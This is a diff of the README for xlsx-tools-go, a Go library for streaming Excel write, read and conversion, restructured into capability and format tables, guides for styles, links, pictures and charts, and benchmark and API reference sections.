@@ -2,22 +2,79 @@
 
 # xlsx-tools-go
 
-Make and read Excel (`.xlsx`) files in Go.
+Write, read and convert Excel files in Go, with flat memory for any number of rows.
 
-Docs: <https://xlsx-tools-go.faberengineering.tech/docs/>. Roadmap: <https://xlsx-tools-go.faberengineering.tech/roadmap/>.
+This is the Go version of [`@faber-eng/xlsx-tools`](https://github.com/faber-eng/xlsx-tools). For the same input, the two libraries write the same sheet XML. For the same file, they read the same rows. Tests compare the writer, the reader and the conversions with the npm package 0.23.1. This document is for Go version v0.13.1.
 
-This is the Go version of [`@faber-eng/xlsx-tools`](https://github.com/faber-eng/xlsx-tools). For the same input, the two libraries write the same sheet XML. For the same file, they read the same rows. Tests compare the writer, the reader and the conversions with the npm package 0.23.1.
+[Install](#install) · [Quick start](#quick-start) · [Guides](#guides) · [Reference](#reference) · [Limits](#limits) · [Performance](#performance) · [Docs](https://xlsx-tools-go.faberengineering.tech/docs/) · [Changelog](https://github.com/faber-eng/xlsx-tools-go/blob/main/CHANGELOG.md) · [npm version](https://github.com/faber-eng/xlsx-tools)
 
-- **Use the HTML that you have.** Your table and its CSS styles become the Excel file. `colspan` and `rowspan` become merged cells.
-- **Large files, low memory.** The library writes the file in parts. 1,000,000 rows take 5 to 7 seconds. Memory use stays at approximately 15 MB for 1,000 rows or 1,000,000 rows.
-- **Read large files.** `ReadRows` reads 1,000,000 rows in 2.7 seconds with 15 MB of memory. It reads `.xlsx` files, Excel 97-2003 `.xls` files, HTML tables, SpreadsheetML 2003 files and tab-separated text. See [Read files](#read-files).
-- **Convert files.** `XlsxToCSV`, `XlsxToJSON`, `CSVToXlsx` and `JSONToXlsx` stream between .xlsx or .xls and CSV or JSON. 1,000,000 rows take 3 seconds with 15 MB of memory. `XlsToXlsx` copies one sheet of any of these files to a new .xlsx file. See [Convert files](#convert-files).
-- **A command.** `xlsx-tools` converts files in a terminal. See [Command line](#command-line).
-- **Numbers and dates.** Declare the type in the header. Excel can then calculate with the values.
-- **More than one sheet.** Write each sheet in turn. Put the tabs in any order.
-- **Pictures and charts.** Put PNG, JPEG and GIF pictures and column, bar, line and pie charts on a sheet, with flat memory. See [Pictures](#pictures) and [Charts](#charts).
-- **Send the file anywhere.** Write to a file, to an HTTP response, or to any `io.Writer`.
-- **One dependency:** [`golang.org/x/net/html`](https://pkg.go.dev/golang.org/x/net/html).
+## Capabilities
+
+| Capability | What it does | Main functions |
+|---|---|---|
+| Write | Makes `.xlsx` files from HTML tables, rows or objects. It writes one batch of rows at a time with flat memory. | `CreateFile`, `NewWriter`, `Convert` |
+| Read | Reads `.xlsx`, `.xls`, and the HTML, XML and text files with an `.xls` name. It gives one row at a time. | `ReadRows`, `ReadObjects`, `OpenWorkbook`, `OpenWorkbookReader`, `OpenWorkbookStream` |
+| Convert | Streams a workbook file to CSV, JSON or NDJSON. Streams CSV or JSON to `.xlsx`. Copies one sheet of any workbook file to `.xlsx`. | `XlsxToCSV`, `XlsxToJSON`, `CSVToXlsx`, `JSONToXlsx`, `XlsToXlsx` and the `...File...` variants |
+| Command line | Converts files and lists the sheets of a file in a terminal. You write no code. | `xlsx-tools convert`, `xlsx-tools sheets` |
+
+## Supported formats
+
+"Convert from" means that the format is the input of a conversion. "Convert to" means that the format is the output of a conversion.
+
+| Format | File names | Read | Write | Convert from | Convert to | Notes |
+|---|---|---|---|---|---|---|
+| Excel workbook (Office Open XML) | `.xlsx` | Yes | Yes | To CSV, JSON, NDJSON | From CSV, JSON, NDJSON, `.xls`, HTML, SpreadsheetML, tab text | A file with a password causes `CodeEncrypted`. |
+| Excel 97-2003 (BIFF8) | `.xls` | Yes | No | To CSV, JSON, NDJSON, `.xlsx` | No | 65,536 rows and 256 columns in each sheet. Excel 5.0, 95 and 2.x to 4.x files cause `CodeUnsupported`. |
+| HTML table | `.html`, `.htm`, or `.xls` | Yes. One sheet for each `<table>`. | The input of the writer | To CSV, JSON, NDJSON, `.xlsx` | No | The writer takes HTML rows as input. It does not write an HTML file. |
+| SpreadsheetML 2003 (Excel "XML Spreadsheet 2003") | `.xml` or `.xls` | Yes | No | To CSV, JSON, NDJSON, `.xlsx` | No | Formula text with `Formulas: true`. |
+| Tab-separated text (Excel "Unicode Text", SAP) | `.xls`, `.tsv` | Yes, one sheet | No | To CSV, JSON, NDJSON, `.xlsx` | Yes (command line `.tsv`: CSV with a tab) | Use `--from xls` for a `.txt` file. |
+| CSV | `.csv` | No. The reader gives `CodeUnsupported` with a hint for `CSVToXlsx`. | No | To `.xlsx` | From any workbook file | CSV to JSON is not supported. Convert to `.xlsx` first. |
+| JSON array | `.json` | No | No | To `.xlsx` | From any workbook file | UTF-8 only. |
+| NDJSON (JSON Lines) | `.ndjson`, `.jsonl` | No | No | To `.xlsx` | From any workbook file | UTF-8 only. |
+
+**The reader finds the format from the first bytes, not from the file name.** A file with the wrong extension works. This is the reason that bank and SAP `.xls` files work. See [Read HTML tables, SpreadsheetML and tab-separated text](#read-html-tables-spreadsheetml-and-tab-separated-text) for the detection order.
+
+Not supported: `.xlsb`, `.ods` (planned, roadmap step 8), Excel 5.0/95 and older `.xls` files, the write of `.xls`, HTML or XML files, and files with a password.
+
+### Text encodings
+
+| Input | Encodings |
+|---|---|
+| HTML, SpreadsheetML, tab-separated text (reader) | UTF-8, UTF-16 LE and BE (with or without a byte order mark), windows-1252. The labels `iso-8859-1`, `latin1` and `us-ascii` mean windows-1252. UTF-32 and other encodings cause `CodeUnsupported`. |
+| CSV (`CSVToXlsx`) | `"utf8"` (default), `"latin1"`, `"utf16le"`. The parser drops a byte order mark. |
+| JSON, NDJSON (`JSONToXlsx`) | UTF-8. |
+| CSV, JSON output | UTF-8. `BOM: true` adds the byte order mark for Excel. |
+
+## Features
+
+| Feature | Write | Read | Key facts | Link |
+|---|---|---|---|---|
+| Streaming with flat memory | Yes | Yes | 1,000,000 rows: write 3.0 s, read 2.7 s, peak memory 24 MB and 15 MB (Go 1.27). The tests check that the heap stays flat. | [Performance](#performance) |
+| Cell types | Numbers, dates, true/false: declare them in the header, or give typed values | `ValueText`, `ValueNumber`, `ValueDate`, `ValueBoolean`, `ValueEmpty` | Values are text by default. Dates before 1900-03-01 stay text. | [Numbers and dates](#numbers-and-dates) |
+| Styles from CSS | Yes | No | Background, color, font size and weight, alignment, borders, wrap, underline. 65,490 different styles in each file. | [Styles](#styles) |
+| Merged cells | Yes, from `colspan` and `rowspan` | No | 1,048,576 in each sheet. A `rowspan` continues across batches. | [Merged cells](#merged-cells) |
+| Formulas | Yes, also array formulas | Yes, with `Formulas: true` (`.xlsx`, SpreadsheetML) | 8,192 characters. The library does not calculate formulas. | [Read formulas](#read-formulas) |
+| Links | Yes (`HYPERLINK` formula) | The cell text | `http`, `https`, `mailto`, `ftp`, `file`, `#Sheet!A1`. 255 characters. | [Formulas, links and dropdown lists](#formulas-links-and-dropdown-lists) |
+| Dropdown lists | Yes, items or a formula | No | 255 characters of items, or `ListFormula`. | [Formulas, links and dropdown lists](#formulas-links-and-dropdown-lists) |
+| Pictures | PNG, JPEG, GIF | Ignored | In a cell or on the sheet. 16 MiB for each picture. 100,000 in each workbook. | [Pictures](#pictures) |
+| Charts | Column, bar, line, pie | Ignored | 255 series. 64 charts on a sheet. No cached values. | [Charts](#charts) |
+| Many sheets | Yes, any tab order | Yes, by name or index | You write one sheet at a time. | [More than one sheet](#more-than-one-sheet) |
+| Sheet layout | Freeze rows, filter buttons, column widths, wrap, row height | No | The writer calculates widths from the first 1,000 rows. | [Sheet layout](#sheet-layout) |
+| Objects | `WriteObjects`, `WriteObjectSeq` | `ReadObjects` | The keys come from the header row. | [Write objects](#write-objects) |
+| Rows without HTML | `WriteRows`, `WriteSeq` | `ReadRows` | `WriteSeq` takes an `iter.Seq[Row]`. | [Write rows without HTML](#write-rows-without-html) |
+| Outputs | A file (`CreateFile`), any `io.Writer`, a `*io.PipeWriter` with `CloseWithError` | | | [Write a large table](#write-a-large-table) |
+| Limits for files from users | | `WithMaxSourceBytes`, `WithMaxUncompressedBytes`, `WithMaxTextBytes`, `WithMaxTextChars`, `WithMaxCells` | All limits are off by default. Set them on a server. | [Read files from users](#read-files-from-users) |
+
+Not supported: formula calculation, rich text, comments, protection, conditional formats (planned, step 9), pivot tables.
+
+## Runtimes
+
+| Item | Value |
+|---|---|
+| Runtime | Go 1.26 or later (`go 1.26.0` in `go.mod`). |
+| Tested in CI | Go 1.26 and 1.27, on Ubuntu, Windows and macOS. |
+| Dependencies | 1 module: `golang.org/x/net`. The library uses its package [`golang.org/x/net/html`](https://pkg.go.dev/golang.org/x/net/html). |
+| Package | A Go module. The command is in `cmd/xlsx-tools`. |
 
 ## Install
 
@@ -25,11 +82,15 @@ This is the Go version of [`@faber-eng/xlsx-tools`](https://github.com/faber-eng
 go get github.com/faber-eng/xlsx-tools-go
 ```
 
-You need Go 1.26 or later.
+To install the command line tool, see [Command line](#command-line):
 
-## Start
+```sh
+go install github.com/faber-eng/xlsx-tools-go/cmd/xlsx-tools@latest
+```
 
-### A small table
+## Quick start
+
+### Write
 
 Use `Convert` when the full table is in one HTML string.
 
@@ -62,7 +123,61 @@ func main() {
 }
 ```
 
-### A large table from a database
+For a large table from a database, see [Write a large table](#write-a-large-table).
+
+### Read
+
+The reader gives one row at a time.
+
+```go
+for row, err := range xlsx.ReadRows("orders.xlsx", xlsx.ReadOptions{}) {
+	if err != nil {
+		return err
+	}
+	fmt.Println(row.Number, row.Values)
+}
+```
+
+### Convert
+
+```go
+if _, err := xlsx.XlsxFileToCSVFile("orders.xlsx", "orders.csv", xlsx.XlsxToCSVOptions{}); err != nil {
+	return err
+}
+if _, err := xlsx.XlsFileToXlsxFile("old.xls", "new.xlsx", xlsx.XlsToXlsxOptions{}); err != nil {
+	return err
+}
+```
+
+```sh
+xlsx-tools convert orders.xlsx orders.csv
+```
+
+## Examples
+
+The [`examples`](https://github.com/faber-eng/xlsx-tools-go/tree/main/examples) folder has 9 programs that you can run. They use the same data as the examples of the npm package. Each example reads rows in pages, as from a database.
+
+```sh
+go run ./examples/01-flat-table
+```
+
+| Example | What it shows |
+|---|---|
+| [01-flat-table](https://github.com/faber-eng/xlsx-tools-go/tree/main/examples/01-flat-table) | A simple table. Header style, cell colors from the data, escaping. |
+| [02-multi-level-header](https://github.com/faber-eng/xlsx-tools-go/tree/main/examples/02-multi-level-header) | Header rows with `colspan` and `rowspan`, and a title row. |
+| [03-grouped-rowspan](https://github.com/faber-eng/xlsx-tools-go/tree/main/examples/03-grouped-rowspan) | Body cells with `rowspan` that continue into the next page. |
+| [04-large-export](https://github.com/faber-eng/xlsx-tools-go/tree/main/examples/04-large-export) | 1,000,000 rows with flat memory use. |
+| [05-outputs](https://github.com/faber-eng/xlsx-tools-go/tree/main/examples/05-outputs) | Output to a file, an HTTP response and a buffer. |
+| [06-multiple-sheets](https://github.com/faber-eng/xlsx-tools-go/tree/main/examples/06-multiple-sheets) | More than one sheet. Tab order. Split large data into sheets. |
+| [07-numbers-and-dates](https://github.com/faber-eng/xlsx-tools-go/tree/main/examples/07-numbers-and-dates) | Number, date and true/false columns with Excel formats. |
+| [08-images](https://github.com/faber-eng/xlsx-tools-go/tree/main/examples/08-images) | Pictures in cells and a logo on the sheet. |
+| [09-charts](https://github.com/faber-eng/xlsx-tools-go/tree/main/examples/09-charts) | Column, line and pie charts, also on a summary sheet. |
+
+## Guides
+
+Each guide shows one task. The [Reference](#reference) has every option.
+
+### Write a large table
 
 Use `CreateFile` or `NewWriter` when the rows come from a database or an API. Send the rows one page at a time.
 
@@ -108,7 +223,7 @@ func export(path string, pages [][]Order) (err error) {
 
 The writer keeps only the open rows and the first 1,000 rows of each sheet in memory. Call `Escape` on each value from the database, so that the value cannot change the HTML.
 
-### Rows without HTML
+### Write rows without HTML
 
 `WriteRows` and `WriteSeq` take `Row` values. They do not parse HTML, so they are faster.
 
@@ -128,7 +243,115 @@ if err := writer.WriteRows(rows); err != nil {
 
 `WriteSeq` takes an `iter.Seq[xlsx.Row]`. Use it to send rows from a database cursor without a slice.
 
+### More than one sheet
+
+```go
+if err := writer.AddSheet("Summary", xlsx.AtPosition(0)); err != nil {
+	return err
+}
+```
+
+Rules:
+
+- Each sheet has its own header, column widths and row limit.
+- You cannot go back to a sheet after `AddSheet`.
+- `Close` returns each sheet in tab order, with its number of rows.
+
+The options of `AddSheet` are in [`AddSheet`](#addsheetname-options).
+
+### Sheet layout
+
+```go
+writer, err := xlsx.NewWriter(output, xlsx.Options{
+	FreezeRows:   1,
+	AutoFilter:   true,
+	MaxRowHeight: 120,
+	Columns: []xlsx.Column{
+		{Width: 30, VerticalAlign: "top"},
+		{Width: 40, Wrap: xlsx.WrapOff},
+	},
+})
+if err != nil {
+	return err
+}
+if _, err := writer.Close(); err != nil {
+	return err
+}
+```
+
+The fields are in [Sheet layout options](#sheet-layout-options). Rules for the row height:
+
+- Without `Columns` and `ColumnWidths`, the writer counts 30 characters for each line.
+- With `Columns` or `ColumnWidths`, the writer uses the width of each column. A text of 100 characters in a column with a width of 20 gets 5 lines. Each line break in the text starts a new line. A column without a width uses the Excel default width of 8.43.
+- A cell with `WrapOff`, or with the CSS `white-space: nowrap`, has one line.
+- The style of a cell has priority over the settings of its column. `Style.Wrap` and `Style.VerticalAlign` set the same values for one cell. The CSS properties `white-space` and `vertical-align` set them in HTML.
+
+### Numbers and dates
+
+By default, each value is text. To make numbers, dates and true/false values that Excel can calculate with, give the type in the header.
+
+```go
+header := `<tr>
+	<th>Item</th>
+	<th data-type="number" data-format="#,##0.00">Amount</th>
+	<th data-type="date" data-format="dd mmm yyyy">Date</th>
+	<th data-type="boolean">Paid</th>
+</tr>`
+if err := writer.WriteHeader(header); err != nil {
+	return err
+}
+```
+
+| Attribute | On a header cell (`<th>`) | On a body cell (`<td>`) |
+|---|---|---|
+| `data-type` | Sets the type of all cells in the column. | Sets the type of this cell. It has priority over the column type. |
+| `data-format` | Sets the Excel number format of the column. | Sets the number format of this cell. |
+| `data-value` | Not used. | The value for Excel. The text in the cell is only for the web page. |
+
+| Type | Accepted text |
+|---|---|
+| `number` | `1234.5`, `-3`, `1,299.50` |
+| `date` | `2026-12-05`, or ISO 8601 with a time |
+| `datetime` | `2026-12-05 14:30`, `2026-12-05T14:30:00Z` |
+| `boolean` | `true`, `false`, `yes`, `no`, `1`, `0` |
+| `text` | All text. Use it for IDs such as `007`. |
+
+- **Text that does not match the type stays text.** The export does not fail.
+- **Use `data-value` for formatted text.** For `$1,299.50`, write `<td data-value="1299.5">$1,299.50</td>`.
+- **Dates before 1 March 1900 stay text.** Excel shows these dates incorrectly.
+- **A date without a format** gets `yyyy-mm-dd`. A date and time without a format gets `yyyy-mm-dd hh:mm:ss`.
+
+### Styles
+
+Put CSS in the `style` attribute of `<td>`, `<th>` or `<tr>`. A style on a cell has priority over the style on its row.
+
+| CSS property | Values |
+|---|---|
+| `background-color`, `background` | `#rgb`, `#rrggbb`, `rgb()`, `rgba()`, color names such as `red` |
+| `color` | The same values as `background-color` |
+| `font-size` | A size in pixels, for example `14px` |
+| `font-weight` | `bold`, `normal`, or a number. 600 or more is bold. |
+| `text-align` | `left`, `center`, `right` |
+| `border` | For example `1px solid #333333` |
+| `border-color` | A color |
+| `border-style` | `thin`, `medium`, `thick`, `none`, `solid`, `hidden` |
+
+Classes: `text-left`, `text-center`, `text-right`, `bold`, `font-bold`, `font-normal`, `border-none`.
+
+The default style is Calibri 11, centered text that goes on more than one line when necessary, thin borders and no fill. Excel shows its gridlines. Set `BackgroundColor` or the CSS `background-color` to fill a cell. The values `none` and `transparent` also give no fill.
+
+`Style.Underline` is `UnderlineOn` or `UnderlineOff`. In CSS, `text-decoration: underline` and `text-decoration: none` set it.
+
+### Merged cells
+
+- `colspan` and `rowspan` become merged cells in Excel.
+- A `rowspan` can continue from one `WriteChunk` call to the next. You can split the pages at any row.
+- A `rowspan` that goes past the last row stops at the last row.
+- A row with no cells is not written. For an empty row, write one empty cell: `xlsx.Row{Cells: []xlsx.Cell{{}}}`.
+
 ### Formulas, links and dropdown lists
+
+#### Formulas
 
 A formula is a text, with or without the first `=`. The cell value is the saved result. The workbook asks Excel to calculate all formulas when it opens. A formula has 8,192 characters at most.
 
@@ -137,6 +360,8 @@ A formula is a text, with or without the first `=`. The cell value is the saved 
 ```
 
 In HTML, use `data-formula` on a cell: `<td data-formula="B2*C2">3</td>`.
+
+#### Links
 
 A link makes a `HYPERLINK` formula in the cell. The cell is blue and underlined, unless the style sets a color or an underline. The cell value is the shown text. Without a value, the shown text is the link. In HTML, the `href` of the first `<a>` in a cell is the link.
 
@@ -148,6 +373,8 @@ A link makes a `HYPERLINK` formula in the cell. The cell is blue and underlined,
 - The schemes `http`, `https`, `mailto`, `ftp` and `file` make a link. A link that starts with `#` goes to a cell. A link without a scheme, for example `page.html`, also makes a link. Other schemes, for example `javascript:`, make no link.
 - A link has 255 characters at most. This is the Excel limit of `HYPERLINK`.
 - A cell cannot have a formula and a link. This causes an error.
+
+#### Dropdown lists
 
 A dropdown list is in the header cell. It applies to the data rows of the column. Items cannot contain a comma. The items have 255 characters at most.
 
@@ -171,9 +398,7 @@ By default, the range of a dropdown list ends at the last row that you write. `L
 
 `ObjectColumn` has the same fields `ListFormula` and `ListLastRow`.
 
-`Style.Underline` is `UnderlineOn` or `UnderlineOff`. In CSS, `text-decoration: underline` and `text-decoration: none` set it.
-
-### Objects
+### Write objects
 
 `WriteObjects` and `WriteObjectSeq` write one `map[string]any` for each row. Before the first row of a sheet, they also write the header row.
 
@@ -225,10 +450,10 @@ if err := writer.WriteRows(rows); err != nil {
 - **In HTML.** An `<img>` in a `<td>` or `<th>` makes a picture. The writer reads `src`, `width`, `height` and `alt`. It decodes only `data:` URIs. The option `ResolveImage` gives the source for any other `src`. Without it, the writer skips the picture, and the text of the cell stays. The writer never opens a file and never uses the network for an HTML `src`. It calls `ResolveImage` one time for each different `src`.
 - **A bad picture.** The writer skips a bad, unsupported or too big picture. The cell text stays. When the cell has no text, the `alt` text becomes the cell text. `Result.SkippedImages` counts the skipped pictures. With `OnImageError: xlsx.ImageErrorStop`, the writer stops with an `*ImageError` instead. A limit of the whole workbook (`MaxImages`, `MaxImageFiles`, `MaxImageTotalBytes`, the zip entry limit) always stops the export.
 - **Equal pictures.** The writer keeps each different picture one time in the file. It finds equal pictures with SHA-256.
-- **Memory.** The writer keeps no picture bytes in memory. It writes each different picture one time to a temporary file in `TempDir`, with mode `0600`. It also writes the anchors of a sheet to a second temporary file. It removes both files when the export ends, on `Abort` and on an error. The media parts of the file use deflate level 1.
+- **Memory.** The writer keeps no picture bytes in memory. See [Memory of the writer](#memory-of-the-writer).
 - **Conversions.** `Convert`, the CSV and JSON conversions and `XlsToXlsx` write no pictures. The reader reads the rows of a file with pictures and ignores the pictures.
 
-The error `*ImageError` has `Code`, `Message` and `Err`. The codes are `CodeBadImage`, `CodeUnsupportedImage`, `CodeImageTooLarge`, `CodeImageSource`, `CodeTooManyImages`, `CodeTooManyImageFiles`, `CodeImageTotalTooLarge` and `CodeTooManyEntries`. The first four are about one picture. `IsSingleImage()` tells which.
+The error `*ImageError` has `Code`, `Message` and `Err`. The causes of each code are in [Errors](#errors). `IsSingleImage()` tells whether a code is about one picture.
 
 ### Charts
 
@@ -268,173 +493,35 @@ if err != nil {
 }
 ```
 
-`AddChart(cell string, chart Chart) error` puts a chart with a fixed size on the open sheet. The cell is the top left corner, for example `"F2"`.
+Add a chart with `AddChart(cell string, chart Chart) error`. The fields of `Chart` are in [`AddChart`](#addchartcell-chart).
 
-| Field of `Chart` | Meaning |
-|---|---|
-| `Type` | `ChartColumn`, `ChartBar`, `ChartLine` or `ChartPie`. Required. |
-| `Grouping` | `ChartClustered` (default) or `ChartStacked`. Only for `ChartColumn` and `ChartBar`. |
-| `Width`, `Height` | The size in CSS pixels, from 1 to 65,535. 0 means the default, 480 by 288. |
-| `OffsetX`, `OffsetY` | The distance from the top left corner of the cell, in pixels. 0 to 65,535. The offset stays inside the cell. |
-| `DataSheet` | The sheet that holds the data, without regard to case. The default is the open sheet. |
-| `Categories`, `CategoriesKey` | The category labels. Set one of them. They have the same forms as `Values` and `Key` of a series. |
-| `Series` | The series. Each `ChartSeries` has `Values` or `Key`, and optional `Name` and `Color`. |
-| `Title`, `XAxisTitle`, `YAxisTitle` | Texts of 255 characters at most (UTF-16 units). `XAxisTitle` is for the category axis. |
-| `Legend` | `LegendRight` (default), `LegendBottom`, `LegendTop`, `LegendLeft` or `LegendNone`. |
-| `DataLabels` | `LabelsValue` shows the values. `LabelsPercent` shows percentages, and is only for `ChartPie`. |
-| `NumberFormat` | The number format of the value axis. A pie chart uses it for the labels. |
-| `NoGridlines` | `true` removes the major gridlines of the value axis. |
-| `NoMarkers` | `true` removes the markers of a `ChartLine` chart. |
+#### Series data
 
 `Values` and `Categories` take one of these:
 
 - A column letter, for example `"B"`. The chart uses all data rows of the data sheet. The writer sets the last row when the data sheet closes, so you do not need to know the row count.
 - A range of one column or one row, for example `"B2:B13"` or `"B3:E3"`. Use capital letters and no sheet name. A range of more than one column and more than one row causes an error.
-- `Key` and `CategoriesKey` give the column of that `WriteObjects` key. Call `WriteObjects` first. A key means the column where it was first placed. If a later `WriteObjects` call on the same sheet places the key in another column, the key is ambiguous and causes `CodeBadRange`. If a later call puts a different key in a column, both keys are ambiguous. The writer keeps the keys of all finished sheets together up to 1,048,576 units (each key counts its length in UTF-16 units plus 32). Past this limit, a key of a later sheet causes `CodeBadRange`. Use a column letter then.
+- `Key` and `CategoriesKey` give the column of that `WriteObjects` key. Call `WriteObjects` first. A key means the column where it was first placed. If a later `WriteObjects` call on the same sheet places the key in another column, the key is ambiguous and causes `CodeBadRange`. If a later call puts a different key in a column, both keys are ambiguous. The writer keeps the keys of all finished sheets together up to a limit. See [Limits](#limits). Past this limit, a key of a later sheet causes `CodeBadRange`. Use a column letter then.
 
 The name of a series is the last header cell of its column, when the sheet has header rows. Set `Name` to use your own text. A range has no automatic name. A series gets a color from the Office palette: `4472C4`, `ED7D31`, `A5A5A5`, `FFC000`, `5B9BD5`, `70AD47`, and then the same colors again. Set `Color: "#RRGGBB"` to change it. A pie chart has no series color: Excel colors each slice.
 
+#### The data sheet
+
 The data sheet must be the open sheet or a sheet that is already complete. The writer cannot point a chart at a sheet that does not exist yet. To make a summary sheet with the charts at the first tab, write the data sheet first. Then call `AddSheet("Summary", xlsx.AtPosition(0))` and add the charts with `DataSheet: "Sheet1"`.
+
+#### No cached values
 
 The file has no cached chart values. Excel, LibreOffice and Google Sheets read the cells and draw the chart. **macOS Quick Look and Numbers show an empty chart**, because they do not read the cells. If your users open the file in one of these programs, do not use charts.
 
+#### Rules
+
 The error `*ChartError` has `Code` and `Message`. `Error()` starts with `xlsx: `. An error stops the export, like other errors of the writer. The writer removes the partial file, and each later call fails, also `Close`. You cannot skip a bad chart and continue.
 
-| Code | Cause |
-|---|---|
-| `CodeBadRange` | A range is not a column or a range of one row or one column, or it is outside the sheet. Also a key that the data sheet does not have. Also a key that the writer did not store (key limit). Also a key in more than one column, or a key that shares its column with a different key. |
-| `CodeBadSheet` | `DataSheet` does not exist. |
-| `CodeBadOption` | A wrong value, for example an unknown `Type`, a text of more than 255 characters, or a color that is not `#RRGGBB`. |
-| `CodeTooManySeries` | More than 255 series, or a pie chart without exactly one series. |
-| `CodeTooManyCharts` | More than 64 charts on a sheet, or 4,096 in a workbook. |
-
-- A chart is one more zip entry. Each sheet with charts also has a drawing and two relationship parts. The reader of this library opens at most 20,000 entries. `CodeTooManyCharts` stops the writer before that limit, and each new sheet is also checked: `AddSheet` fails with a `*WorkbookLimitError` when the file would have more entries.
 - A chart and a picture on the same sheet share one drawing. A workbook with charts and no pictures makes no picture store. `Result.Images` is 0.
-- Each chart waits in memory as a small description until its sheet closes. The writer writes the chart part at that time. A test writes 200,000 rows with 4 charts, and the heap changes by less than 4 MB. 1,000,000 rows with and without 4 charts take the same time.
-- A sheet name cannot hold a control character, a lone surrogate, U+FFFE or U+FFFF. `AddSheet` and `Options.SheetName` refuse such a name.
 - The reader ignores charts. `ReadRows` gives the same rows with and without charts.
 - This version has no percent stacked, area, scatter or doughnut charts. It has no second axis, axis limits, trend lines, 3D, colors for single points, charts on their own sheet or cached values.
 
-## Examples
-
-The [`examples`](examples/README.md) folder has 9 programs. They use the same data as the examples of the npm package.
-
-```sh
-go run ./examples/01-flat-table
-```
-
-## Speed and memory
-
-These results come from a Windows 10 laptop (AMD Ryzen 5 4600H) with Go 1.27. Each row has 5 columns (a number, two texts, a decimal and a status) and the writer adds its default style to each cell. The rows and the npm numbers come from `bench/compare/run.js` of the npm package 0.23.0 (Node.js 26). The Go numbers are for version 0.13.0. Each number is the median of 3 runs.
-
-| Rows | Library | Time | Memory (peak) | File size |
-|---|---|---|---|---|
-| 100,000 | npm 0.23.0 | 0.9 s | 107 MB | 3.4 MB |
-| 100,000 | **Go** | **0.3 s** | **23 MB** | **3.5 MB** |
-| 1,000,000 | npm 0.23.0 | 7.7 s | 134 MB | 33 MB |
-| 1,000,000 | **Go** | **3.0 s** | **24 MB** | **35 MB** |
-
-"Memory (peak)" is the largest memory use of the process during the export. The Go files are a little larger because the compression is the same as zlib level 5 or 6.
-
-The library compresses the sheet in a second goroutine. Thus, the HTML parser and the compression run at the same time.
-
-Run the benchmarks:
-
-```sh
-go test -run '^$' -bench Export -benchmem
-```
-
-The table above comes from `bench/compare`. Run `go build .` in that folder, then `./compare ours write 1000000`.
-
-## API
-
-### `CreateFile(path, options)` and `NewWriter(output, options)`
-
-`CreateFile` makes the file. If the export fails, `Abort` removes the partial file.
-
-`NewWriter` writes to an `io.Writer`, for example an `http.ResponseWriter`. `Close` does not close this writer. Close it yourself.
-
-| Method | What it does |
-|---|---|
-| `WriteHeader(html string)` | Writes the header rows of the open sheet. Call it one time for each sheet, before the data rows. |
-| `WriteHeaderRows(rows []Row)` | The same as `WriteHeader`, with `Row` values. |
-| `WriteChunk(html string)` | Writes data rows from an HTML fragment that contains `<tr>` elements. |
-| `WriteHTML(input io.Reader)` | The same as `WriteChunk`. It reads the HTML from a reader. |
-| `WriteRows(rows []Row)` | Writes data rows without HTML. |
-| `WriteSeq(rows iter.Seq[Row])` | Writes data rows from an iterator. |
-| `AddSheet(name string, options ...SheetOption)` | Completes the open sheet and starts a new sheet. Before the first row, it gives a name to the first sheet. |
-| `AddImage(source ImageSource, cell string, options ...ImageOption)` | Puts a picture with a fixed size on the open sheet. See [Pictures](#pictures). |
-| `AddChart(cell string, chart Chart)` | Puts a chart with a fixed size on the open sheet. See [Charts](#charts). |
-| `Close() (Result, error)` | Completes the file. Call it one time, after the last row. |
-| `Abort(cause error) error` | Stops the export. Removes the partial file of `CreateFile`. If the output has a `CloseWithError` method, for example `*io.PipeWriter`, `Abort` calls it with `cause`. The reader then gets the error, not a complete file. Without a cause, the reader gets `ErrExportStopped`. |
-| `RowCount() int` | The number of rows in the open sheet, with the header rows. |
-| `RemainingRows() int` | The number of rows that the open sheet can still hold. |
-
-When a method returns an error, the writer stops the export. The next calls return an error.
-
-`Options`:
-
-| Field | Default | What it does |
-|---|---|---|
-| `SheetName` | `"Sheet1"` | The name of the first sheet. |
-| `ColumnWidths` | none | The width of each column of the first sheet, in characters, from column A. For example `[]float64{8, 40}`. Each width is more than 0 and not more than 255. With this field, the writer does not calculate the widths and does not hold back rows. Columns after the last width get the Excel default width. |
-| `Columns`, `FreezeRows`, `AutoFilter`, `MaxRowHeight` | none | See [Sheet layout](#sheet-layout). |
-| `WidthSampleRows` | `1000` | The number of rows that the writer uses to calculate the column widths, when you do not set `ColumnWidths`. The writer also stops holding rows at 131,072 cells or at 1,048,576 characters of text. |
-| `ExpectedRows` | `0` | The number of data rows that you expect. If this number is more than the sheet limit, `NewWriter` fails before it writes data. |
-| `MaxRows` | `1048576` | The maximum number of rows in each sheet. Use a smaller value to test the limit. |
-| `DetectNumbers` | `false` | Converts plain number text such as `1234.5` in body cells to numbers. Text with a leading zero (`007`) or more than 11 digits stays text. |
-| `Location` | `time.Local` | The time zone for a `time.Time` value, and for date text with an offset such as `Z`. Use `time.UTC` to keep UTC times. |
-| `Logger` | none | A function that receives progress messages. The writer does not write to the console. |
-| `ResolveImage` | none | A function `func(src string) (ImageSource, error)` that gives the picture for an HTML `<img src>` that is not a `data:` URI. Return `nil, nil` to skip the picture. The writer calls it one time for each different `src`. |
-| `TempDir` | the system temporary folder | The folder for the temporary files of the pictures. |
-| `MaxImageBytes` | 16 MiB | The maximum size of one picture. The writer skips a bigger picture. The maximum value is 4,000,000,000. |
-| `MaxImages` | `100000` | The maximum number of pictures that the writer tries to place, with the skipped pictures. More pictures stop the export. |
-| `MaxImageFiles` | `10000` | The maximum number of different pictures. The maximum value is 60,000. More stop the export. |
-| `MaxImageTotalBytes` | 1 GiB | The maximum total size of the different pictures. The maximum value is 4,000,000,000. More stop the export. |
-| `OnImageError` | `ImageErrorSkip` | `ImageErrorSkip` skips a bad picture. `ImageErrorStop` stops the export with an `*ImageError`. |
-
-### More than one sheet
-
-```go
-if err := writer.AddSheet("Summary", xlsx.AtPosition(0)); err != nil {
-	return err
-}
-```
-
-- `AtPosition(n)` sets the tab position, from 0. The default is after the last tab.
-- `WithExpectedRows(n)` gives the number of data rows that you expect in this sheet.
-- `WithColumnWidths(8, 40)` sets the width of each column of this sheet, in characters, from column A.
-- `WithColumns`, `WithFreezeRows`, `WithAutoFilter` and `WithMaxRowHeight` set the layout of this sheet. See [Sheet layout](#sheet-layout).
-- Each sheet has its own header, column widths and row limit.
-- You cannot go back to a sheet after `AddSheet`.
-- `Close` returns each sheet in tab order, with its number of rows.
-
